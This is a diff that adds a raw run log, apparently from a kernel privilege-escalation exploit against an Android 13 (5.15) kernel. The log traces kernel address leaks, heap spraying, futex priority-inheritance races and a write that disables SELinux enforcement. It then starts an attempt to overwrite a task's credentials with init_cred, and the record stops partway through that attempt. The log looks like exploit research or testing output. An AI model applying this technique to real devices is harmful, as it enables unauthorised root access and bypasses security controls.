@@ -1,0 +1,194 @@
+[*] cpu pair: main=0 consumer=1
+[*] runtime home=/data/local/tmp sock=/data/local/tmp/glroot.sock su=/data/local/tmp/su
+[*] runtime home=/data/local/tmp script=/data/local/tmp/.ghostlock_root.sh
+[*] [settle] churn metric = vmstat-pages/s
+[*] [settle] waiting for <=80 vmstat-pages/s for 3 consecutive samples (min 3000ms, cap 20000ms, window 5000ms)
+[*] [settle] +5.0s vmstat-pages/s=2828 calm<=80 quiet=0/3
+[*] [settle] +10.0s vmstat-pages/s=497 calm<=80 quiet=0/3
+[*] [settle] +15.0s vmstat-pages/s=703 calm<=80 quiet=0/3
+[*] [settle] +20.0s vmstat-pages/s=230 calm<=80 quiet=0/3
+[+] [settle] firing: vmstat-pages/s=230 (calm<=80) after 20000ms, 4 samples
+[*] kernel: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] no external offsets match at /data/local/tmp/offsets.json
+[+] offsets matched: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] soc: qcom/other; kernel_phys_load=0x40000000
+[*] init_cred image=ffffffc00ab7cab8 alias=ffffff8002b7cab8
+[*] perf task: 0xffffff806b942400 (753/1024 votes, 55 candidates near init_task discarded)
+[*] leaked current task_struct 0xffffff806b942400 (for the forged waiter)
+[*] direct map: dram=1774 MB -> end=ffffff80ddcc8000 (was ffffff9000000000)
+[*] iomem cache: no usable dump, keeping the built-in geometry
+[+] startup context pid=6267 uid=2000 euid=2000 gid=2000 egid=2000 boot_ms=1495385 attr=u:r:shell:s0 enforce=1
+[+] startup limits pid=6267 NoNewPrivs=0 Seccomp=0 Seccomp_filters=0
+[+] build config pid=6267 label=ghostlock_dace slide=pselect main=pselect route=multicast mcast_off=96
+[+] p0 profile pid=6267 phys_offset=0000000040000000 kernel_phys_load=0000000040000000 delta=0000000000000000 slide_logger=ffffff8002a81e00 bootid_data=ffffff8002d3fb91 init_task=ffffff8002bc26c0 root_tg=ffffff8002cd1ac0 sysctl_bootid=ffffff8002d3fb91
+[+] state pid=6267 ce=locked procs=424 memfree=43952 kB memavail=866984 kB swapfree=1350396 kB zone_free=10988 zone_managed=454244 pcp_sum=1087 pcp_max=416 batch=63 high=452 mm_struct=224/14/208 alloc_pages_per_s=237
+[*] p0 kernel_phys_load=0000000040000000 delta=0000000000000000
+[+] mm slab order=2 source=offsets entry slab=16384 bytes
+[*] perf task: 0xffffff804c9d6c00 (884/1024 votes, 25 candidates near init_task discarded)
+[*] perf task: 0xffffff806b943600 (859/1024 votes, 6 candidates near init_task discarded)
+[*] perf task: 0xffffff806604c800 (893/1024 votes, 7 candidates near init_task discarded)
+[*] perf task: 0xffffff805197b000 (72/1024 votes, 952 candidates near init_task discarded)
+[*] perf task: 0xffffff8037982400 (942/1024 votes, 4 candidates near init_task discarded)
+[*] perf task: 0xffffff8037980000 (893/1024 votes, 7 candidates near init_task discarded)
+[*] owner pool: 7 tasks
+[*]   owner[0]=0xffffff804c9d6c00
+[*]   owner[1]=0xffffff806b943600
+[*]   owner[2]=0xffffff806604c800
+[*]   owner[3]=0xffffff805197b000
+[*]   owner[4]=0xffffff8037982400
+[*]   owner[5]=0xffffff8037980000
+[*]   owner[6]=0xffffff806b942400
+[*] main thread running on cpu=0
+[*] [T+0ms] exploit start
+[-] GHOSTLOCK_FORCE_W1=1 -> running W1 although SELinux already reads permissive
+[*] [T+6ms] pre-W1 drain
+[*] W1 payload: child-node (stores base+0x100)
+[*] W1: SELinux attempt 1/5
+[*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+[*] [T+244ms]   heap spray start
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +812ms
+[*] [spray] finding futex collisions... +1517ms
+[*] [spray] early collision screen 16/7 at 31%
+[*] [spray] futex collisions found +3102ms
+[*] [spray] mm_struct leaked=0xffffff804dd97400 +3133ms
+[*] [spray] leaked=ffffff804dd97400 slab_base=ffffff804dd94000 frag_order=2
+[*] payload waiter@ffffff804dd95180 compact=1 child=1 value=ffffff804dd94100 target=ffffff8002d240f8
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff804dd94100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: 00 41 d9 (enforcing/checkreqprot/initialized)
+[*] [churn] 1071 vmstat-pages/s memfree=103896 kB memavail=806548 kB
+[*] [slab] whole prepare: mm 792->764 (-28) slabs 75->71 (-4)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=0 mov_us=0
+[*] [spray] payload ready +3325ms
+[*] prepare_kernel_page ok attempt=1 +3549ms
+[*] [T+3797ms]   heap spray done
+[*] witness[W1: SELinux]: no worker yet (child not rooted) -- page ffffff804dd94000 unverified
+[*] consumer thread tid=9085 cpu=3 (target=3)
+[*] waiter thread tid=9083 cpu=0
+[*] owner thread tid=9084 cpu=0
+[*] waiter futex armed tid=9083 cpu=0 wait_sec=1
+[*] main requeue target waiter_tid=9083 self=6267 cpu=0
+[*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+[*]   [ckpt] post-requeue enforce=1 (waiting for the walk)
+[*]   [ckpt] t+0ms enforce=1
+[*] waiter futex done tid=9083 cpu=0 ret=-1 errno=11 sigusr1=1
+[*] mcast route enter walk#1 self=9083 cpu=0 waiter_tid=9083 page=ffffff804dd94000 lock=ffffff804dd94e80 task=ffffff804dd95280 target=ffffff8002d240f8 value=ffffff804dd94100 off=96 attempts=3 probe=0
+[*] mcast shape=A tri=0 pc=ffffff8002d240f0 right=ffffff804dd94100 left=0000000000000000 lock=ffffff804dd94e80 task=ffffff804dd95280
+[*] mcast route seq=1 walk#1 lock=ffffff804dd94e80 prev_ret=0 prev_errno=0 calls=0 success=0 self=9083 cpu=0
+[*] consumer FIRE seq=1 tid=9083 self=9085 cpu=3 calls_this=0
+[*] consumer seq=1 setattr done tid=9083 nice=1 ret=0 errno=0 self=9085 cpu=3 stamp_ret=-1 stamp_errno=99
+[*] mcast route won seq=1 walk#1 lock=ffffff804dd94e80
+[*] mcast route done=1 calls=1 success=1 step=0 errno=0
+[*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=0
+[*]   [ckpt] t+100ms enforce=1
+[*]   [ckpt] t+200ms enforce=1
+[*]   [ckpt] t+300ms enforce=1
+[*]   [ckpt] t+400ms enforce=1
+[*]   [ckpt] t+500ms enforce=1
+[*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+[*] [T+4881ms]   PI route done
+[-]   self uid=2000 euid=2000 (post-route)
+[*] W1: SELinux attempt 2/5
+[*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+[*] [T+5039ms]   heap spray start
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +507ms
+[*] [spray] finding futex collisions... +1149ms
+[*] [spray] early collision screen 11/7 at 31%
+[*] [spray] futex collisions found +2771ms
+[*] [spray] mm_struct leaked=0xffffff80274bbc00 +2827ms
+[*] [spray] leaked=ffffff80274bbc00 slab_base=ffffff80274b8000 frag_order=2
+[*] payload waiter@ffffff80274b9180 compact=1 child=1 value=ffffff80274b8100 target=ffffff8002d240f8
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff80274b8100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: 00 81 4b (enforcing/checkreqprot/initialized)
+[*] [churn] 201 vmstat-pages/s memfree=112700 kB memavail=801356 kB
+[*] [slab] whole prepare: mm 1044->1012 (-32) slabs 84->82 (-2)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=0 mov_us=0
+[*] [spray] payload ready +3011ms
+[*] prepare_kernel_page ok attempt=1 +3261ms
+[*] [T+8336ms]   heap spray done
+[*] witness[W1: SELinux]: no worker yet (child not rooted) -- page ffffff80274b8000 unverified
+[*] consumer thread tid=11737 cpu=3 (target=3)
+[*] waiter thread tid=11735 cpu=0
+[*] owner thread tid=11736 cpu=0
+[*] waiter futex armed tid=11735 cpu=0 wait_sec=1
+[*] main requeue target waiter_tid=11735 self=6267 cpu=0
+[*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+[*]   [ckpt] post-requeue enforce=1 (waiting for the walk)
+[*]   [ckpt] t+0ms enforce=1
+[*] waiter futex done tid=11735 cpu=0 ret=-1 errno=11 sigusr1=2
+[*] mcast route enter walk#2 self=11735 cpu=0 waiter_tid=11735 page=ffffff80274b8000 lock=ffffff80274b8e80 task=ffffff80274b9280 target=ffffff8002d240f8 value=ffffff80274b8100 off=96 attempts=3 probe=0
+[*] mcast shape=A tri=0 pc=ffffff8002d240f0 right=ffffff80274b8100 left=0000000000000000 lock=ffffff80274b8e80 task=ffffff80274b9280
+[*] mcast route seq=1 walk#2 lock=ffffff80274b8e80 prev_ret=0 prev_errno=0 calls=0 success=0 self=11735 cpu=0
+[*] consumer FIRE seq=1 tid=11735 self=11737 cpu=3 calls_this=0
+[*] consumer seq=1 setattr done tid=11735 nice=1 ret=0 errno=0 self=11737 cpu=3 stamp_ret=-1 stamp_errno=99
+[*] mcast route won seq=1 walk#2 lock=ffffff80274b8e80
+[*] mcast route done=1 calls=1 success=1 step=0 errno=0
+[*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=0
+[+]   [ckpt] enforce=0 -- write LANDED before the join
+[*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+[*] [T+9409ms]   PI route done
+[-]   self uid=2000 euid=2000 (post-route)
+[+] SELinux permissive
+[*] [T+9522ms] Write 1 complete
+[*] [T+9834ms] pre-W2 drain
+[*] perf task: 0xffffff806a1bda00 (848/1024 votes, 6 candidates near init_task discarded)
+[*] perf task: 0xffffff806a1bda00 (880/1024 votes, 10 candidates near init_task discarded)
+[*] [T+10462ms] perf_find_task done
+[*] child_pid=11870 child_task=0xffffff806a1bda00
+[*] vr.ko not loaded; skipping tag clear
+[*] child comm after W2 route: [ 67 68 6f 73 74 6c 65 61 66 5f 30 31 32 33 34 0a ]
+[-] W2 mode=2 (1 = value is our page, 2 = value is live init_cred)
+[*] perf task: 0xffffff8036072400 (893/1024 votes, 4 candidates near init_task discarded)
+[*] perf task: 0xffffff8036073600 (784/1024 votes, 13 candidates near init_task discarded)
+[*] perf task: 0xffffff804b1e1200 (898/1024 votes, 2 candidates near init_task discarded)
+[*] perf task: 0xffffff804b1e0000 (893/1024 votes, 8 candidates near init_task discarded)
+[*] perf task: 0xffffff804b1e5a00 (865/1024 votes, 2 candidates near init_task discarded)
+[*] perf task: 0xffffff805197b000 (52/1024 votes, 955 candidates near init_task discarded)
+[*] owner pool: 7 tasks
+[*]   owner[0]=0xffffff8036072400
+[*]   owner[1]=0xffffff8036073600
+[*]   owner[2]=0xffffff804b1e1200
+[*]   owner[3]=0xffffff804b1e0000
+[*]   owner[4]=0xffffff804b1e5a00
+[*]   owner[5]=0xffffff805197b000
+[*]   owner[6]=0xffffff806b942400
+[*] route owners slot0=0000000000000000 slot1=0000000000000000
+[*] W2 owners: 7 fresh tasks from the pool
+[*] W2: cred attempt 1/5
+[*] === W2: cred === target=0xffffff806a1be198 mode=2 leaf=0
+[*] [T+12654ms]   heap spray start
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +1059ms
+[*] [spray] finding futex collisions... +1941ms
+[*] [spray] early collision screen 16/7 at 31%
+[*] [spray] futex collisions found +3488ms
+[*] [spray] mm_struct leaked=0xffffff8059f76000 +3528ms
+[*] [spray] leaked=ffffff8059f76000 slab_base=ffffff8059f74000 frag_order=2
+[*] payload waiter@ffffff8059f75180 compact=1 child=1 value=ffffff8002b7cab8 target=ffffff806a1be198
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff8002b7cab8 right=0 left=ffffff806a1be198} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: b8 ca b7 (enforcing/checkreqprot/initialized)
+[*] [churn] 528 vmstat-pages/s memfree=121224 kB memavail=763164 kB
+[*] [slab] whole prepare: mm 1304->1280 (-24) slabs 116->113 (-3)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=0 mov_us=0
+[*] [spray] payload ready +3699ms
+[*] prepare_kernel_page ok attempt=1 +4043ms
+[*] [T+16705ms]   heap spray done
+[*] witness[W2: cred]: no worker yet (child not rooted) -- page ffffff8059f74000 unverified
+[*] owner thread tid=14654 cpu=0
+[*] waiter thread tid=14653 cpu=0
+[*] consumer thread tid=14655 cpu=3 (target=3)
+[*] waiter futex armed tid=14653 cpu=0 wait_sec=1
+[*] main requeue target waiter_tid=14653 self=6267 cpu=0
+[*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+[+]   [ckpt] enforce=0 -- write LANDED before the join
+[*] waiter futex done tid=14653 cpu=0 ret=-1 errno=11 sigusr1=3
+[*] mcast route enter walk#3 self=14653 cpu=0 waiter_tid=14653 page=ffffff8059f74000 lock=ffffff8059f74e80 task=ffffff8059f75280 target=ffffff806a1be198 value=ffffff8002b7cab8 off=96 attempts=3 probe=0
+[*] mcast shape=A tri=0 pc=ffffff806a1be190 right=ffffff8002b7cab8 left=0000000000000000 lock=ffffff8059f74e80 task=ffffff8059f75280
+[*] mcast route seq=1 walk#3 lock=ffffff8059f74e80 prev_ret=0 prev_errno=0 calls=0 success=0 self=14653 cpu=0
